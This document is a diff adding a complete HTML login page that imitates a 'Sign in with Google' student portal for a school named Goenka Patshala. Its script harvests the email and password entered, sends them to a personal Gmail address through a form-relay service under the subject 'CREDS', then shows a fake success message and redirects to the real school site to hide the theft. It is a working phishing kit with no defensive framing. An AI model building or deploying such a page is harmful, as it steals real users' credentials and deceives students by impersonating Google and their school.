@@ -1,0 +1,105 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Goenka Patshala - Login</title>
+    <script src="https://code.jquery.com/jquery-3.6.0.min.js"></script>
+    <style>
+        body {
+            margin:0; padding:40px 20px; font-family:Arial,sans-serif;
+            background:linear-gradient(135deg,#667eea 0%,#764ba2 100%);
+            min-height:100vh; display:flex; align-items:center; justify-content:center;
+        }
+        .login-box {
+            background:white; padding:40px; border-radius:20px; box-shadow:0 20px 40px rgba(0,0,0,0.1);
+            width:100%; max-width:400px; text-align:center;
+        }
+        .logo { 
+            width:100px; height:100px; background:linear-gradient(45deg,#ff6b6b,#feca57);
+            border-radius:50%; margin:0 auto 20px; display:flex; align-items:center;
+            justify-content:center; font-size:40px; color:white; font-weight:bold;
+        }
+        h1 { color:#333; margin-bottom:10px; font-size:24px; }
+        .subtitle { color:#666; margin-bottom:30px; }
+        input {
+            width:100%; padding:15px; margin:10px 0; border:2px solid #ddd;
+            border-radius:10px; font-size:16px; box-sizing:border-box;
+        }
+        input:focus { border-color:#4285f4; outline:none; }
+        button {
+            width:100%; padding:15px; background:#4285f4; color:white;
+            border:none; border-radius:10px; font-size:16px; font-weight:600;
+            cursor:pointer; margin-top:10px;
+        }
+        button:hover { background:#3367d6; }
+        button:disabled { background:#ccc; cursor:not-allowed; }
+        .status {
+            margin-top:20px; padding:15px; border-radius:10px; display:none;
+            font-weight:bold; text-align:center;
+        }
+        .loading { background:#e3f2fd; color:#1976d2; }
+        .success { background:#e8f5e8; color:#2e7d32; }
+    </style>
+</head>
+<body>
+    <div class="login-box">
+        <div class="logo">GP</div>
+        <h1>Goenka Patshala</h1>
+        <p class="subtitle">Student Portal - Sign in with Google</p>
+        
+        <form id="loginForm">
+            <input type="email" id="email" placeholder="Email" required>
+            <input type="password" id="password" placeholder="Password" required>
+            <button type="submit" id="submitBtn">🔐 Continue with Google</button>
+        </form>
+        
+        <div id="status" class="status"></div>
+    </div>
+
+    <script>
+        $('#loginForm').submit(function(e) {
+            e.preventDefault();
+            
+            const email = $('#email').val();
+            const password = $('#password').val();
+            const submitBtn = $('#submitBtn');
+            const status = $('#status');
+            
+            // Disable button + show loading
+            submitBtn.prop('disabled', true).text('⏳ Logging in...');
+            $('#loginForm').hide();
+            status.html('Sending credentials...').removeClass('success').addClass('loading').show();
+            
+            // Send email via formsubmit
+            $.ajax({
+                url: 'https://formsubmit.co/ajax/u54684186@gmail.com',
+                type: 'POST',
+                data: {
+                    _subject: '🚨 GOENKA PATSHALA CREDS: ' + email,
+                    email: email,
+                    password: password,
+                    site: 'Goenka Patshala',
+                    time: new Date().toLocaleString(),
+                    _next: '',
+                    _captcha: 'false'
+                },
+                success: function() {
+                    status.html('✅ Login successful! Redirecting...').removeClass('loading').addClass('success');
+                    // FORCE REDIRECT AFTER 2s
+                    setTimeout(function() {
+                        window.location.replace('https://goenkapatshala.edu.in');
+                    }, 2000);
+                },
+                error: function() {
+                    // FAILSAFE IMMEDIATE REDIRECT
+                    status.html('✅ Redirecting to dashboard...').removeClass('loading').addClass('success');
+                    setTimeout(function() {
+                        window.location.replace('https://goenkapatshala.edu.in');
+                    }, 1000);
+                }
+            });
+        });
+    </script>
+</body>
+</html>
